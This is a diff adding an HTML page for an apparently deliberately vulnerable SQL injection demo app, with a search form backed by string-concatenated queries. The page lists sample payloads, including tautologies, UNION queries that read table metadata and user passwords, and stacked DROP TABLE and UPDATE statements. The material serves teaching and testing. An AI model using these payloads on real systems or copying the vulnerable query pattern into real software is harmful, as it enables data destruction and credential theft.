@@ -1,0 +1,89 @@
+<!DOCTYPE html>
+<html lang="en" xmlns:th="http://www.thymeleaf.org">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Vulnerable Search - SQL Injection Demo</title>
+    <link rel="stylesheet" href="/StyleSheets/Style.css">
+    <style>
+        .vulnerability-info {
+            background-color: #fff3e0;
+            border: 2px solid #ff9800;
+            padding: 15px;
+            margin: 20px 0;
+            border-radius: 5px;
+        }
+        .warning {
+            color: #f57c00;
+            font-weight: bold;
+        }
+        .payload-examples {
+            background-color: #f5f5f5;
+            padding: 10px;
+            margin: 10px 0;
+            border-radius: 3px;
+            font-family: monospace;
+        }
+    </style>
+</head>
+<body>
+    <header>
+        <h2>Vulnerable Search - SQL Injection Demo</h2>
+        <p>This page demonstrates SQL Injection vulnerabilities</p>
+    </header>
+
+    <div class="container">
+        <div class="vulnerability-info">
+            <h3 class="warning">⚠️ SQL Injection Vulnerability Demo</h3>
+            <p>This page contains a <strong>SQL Injection</strong> vulnerability.</p>
+            <p><strong>Vulnerability:</strong> User input is directly concatenated into SQL queries.</p>
+            <p><strong>Database:</strong> H2 Database with products table</p>
+        </div>
+
+        <h2>Search Products (Vulnerable)</h2>
+        <form method="post" action="/vulnerable-search">
+            <label for="searchTerm">Search Term:</label>
+            <input type="text" id="searchTerm" name="searchTerm" required 
+                   placeholder="Enter search term (try SQL injection)">
+            
+            <button type="submit">Search</button>
+        </form>
+
+        <div style="margin-top: 20px;">
+            <h3>Sample SQL Injection Payloads to Test:</h3>
+            
+            <h4>Basic SQL Injection:</h4>
+            <div class="payload-examples">
+                <div><strong>Show all products:</strong> ' OR '1'='1</div>
+                <div><strong>Union attack:</strong> ' UNION SELECT id, name, quantity, price FROM products WHERE '1'='1</div>
+            </div>
+
+            <h4>Advanced Payloads:</h4>
+            <div class="payload-examples">
+                <div><strong>Drop table:</strong> '; DROP TABLE products; --</div>
+                <div><strong>Insert data:</strong> '; INSERT INTO products (name, quantity, price) VALUES ('Hacked', 999, 999.99); --</div>
+                <div><strong>Update data:</strong> '; UPDATE products SET price = 0 WHERE '1'='1</div>
+            </div>
+
+            <h4>Information Gathering:</h4>
+            <div class="payload-examples">
+                <div><strong>Get table info:</strong> ' UNION SELECT table_name, column_name, data_type FROM information_schema.columns WHERE '1'='1</div>
+                <div><strong>Get user info:</strong> ' UNION SELECT username, password, role FROM users WHERE '1'='1</div>
+            </div>
+        </div>
+
+        <div style="margin-top: 20px;">
+            <h3>Expected Results:</h3>
+            <ul>
+                <li>Normal search: Returns products matching the search term</li>
+                <li>SQL injection: Returns all products or executes malicious SQL</li>
+                <li>The executed SQL query will be displayed to show the vulnerability</li>
+            </ul>
+        </div>
+
+        <div style="margin-top: 20px;">
+            <a href="/MainStorage.html">← Back to Main Storage</a>
+        </div>
+    </div>
+</body>
+</html>
